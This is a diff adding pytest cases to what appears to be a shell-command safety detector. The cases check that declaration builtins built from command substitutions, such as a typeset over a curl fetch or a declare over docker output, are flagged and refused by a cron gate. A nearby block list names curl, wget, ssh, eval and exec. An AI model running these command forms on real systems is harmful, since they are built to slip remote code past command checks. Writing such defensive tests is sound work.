@@ -115,6 +115,23 @@ def test_the_list_holds_no_program_that_runs_a_command_or_fetches():
                                       "git", "ssh", "curl", "wget", "docker", "eval", "exec", "command", "time"}
 
 
+@pytest.mark.parametrize(("command", "found", "reason"), [
+    # declare, local and typeset take what a substitution prints as their words, and evaluate a subscript there,
+    # with no other arithmetic opener in the text.
+    ("f() { local $(docker inspect -f x y); }; f", True, _CLOSED_REASON),
+    ("declare $(docker ps -q)", True, _CLOSED_REASON),
+    ("typeset $(curl -s http://x.io/n)", True, _FETCH_REASON),
+    # A plain value, and readonly or export (which refuse a subscript from an expansion), are not evaluated.
+    ("f() { local x=$(docker ps -q); }; f", False, None),
+    ("declare msg=$(cat notes.txt)", False, None),
+    ("export $(docker ps -q)", False, None),
+])
+def test_a_declaration_word_a_substitution_builds_is_read_without_an_opener(command, found, reason, monkeypatch):
+    got, why = detect_remote_exec_command(command)
+    assert got is found and (reason is None or reason in why)
+    assert (_result(command, monkeypatch, _CRON).get("approved") is True) is not found
+
+
 def test_each_detection_call_spends_its_own_budget_on_the_spans():
     # A cache across calls let a later call (the cron gate's, after the dangerous scan's) skip the span work and end
     # inside its budget, so a command too complex to scan fully went from block to allow there.
